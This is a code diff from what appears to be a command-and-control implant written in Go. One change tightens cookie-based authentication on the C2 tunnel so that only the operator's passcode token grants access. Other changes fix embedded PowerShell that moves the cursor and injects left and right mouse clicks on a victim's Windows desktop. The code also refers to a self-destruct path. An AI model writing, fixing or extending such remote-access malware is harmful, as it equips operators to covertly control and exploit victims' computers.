@@ -1402,9 +1402,7 @@ func handleTunnelRequest(req TunnelRequest) {
 		}
 	}
 	passToken := getPasscodeToken()
-	isSessionAuth := strings.Contains(cookieHeader, "c2_session="+passToken) ||
-		strings.Contains(cookieHeader, "c2_auth_token=") ||
-		strings.Contains(cookieHeader, "c2_target_device=") ||
+	isSessionAuth := (passToken != "" && strings.Contains(cookieHeader, "c2_session="+passToken)) ||
 		(key != "" && key == c2Passcode)
 
 	if path == "/self-destruct" {
@@ -1838,8 +1836,8 @@ func dispatchDesktopClick(px, py int) {
 		psScript := fmt.Sprintf(`
 Add-Type -AssemblyName System.Windows.Forms
 $screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
-$x = [int]($screen.Width * %%d / 100)
-$y = [int]($screen.Height * %%d / 100)
+$x = [int]($screen.Width * %d / 100)
+$y = [int]($screen.Height * %d / 100)
 [System.Windows.Forms.Cursor]::Position = New-Object System.Drawing.Point($x, $y)
 $signature = '[DllImport("user32.dll")] public static extern void mouse_event(int flags, int dx, int dy, int data, int extra);'
 if (-not ([System.Management.Automation.PSTypeName]'Win32Mouse').Type) {
@@ -1864,8 +1862,8 @@ func dispatchDesktopRightClick(px, py int) {
 		psScript := fmt.Sprintf(`
 Add-Type -AssemblyName System.Windows.Forms
 $screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
-$x = [int]($screen.Width * %%d / 100)
-$y = [int]($screen.Height * %%d / 100)
+$x = [int]($screen.Width * %d / 100)
+$y = [int]($screen.Height * %d / 100)
 [System.Windows.Forms.Cursor]::Position = New-Object System.Drawing.Point($x, $y)
 $signature = '[DllImport("user32.dll")] public static extern void mouse_event(int flags, int dx, int dy, int data, int extra);'
 if (-not ([System.Management.Automation.PSTypeName]'Win32Mouse').Type) {
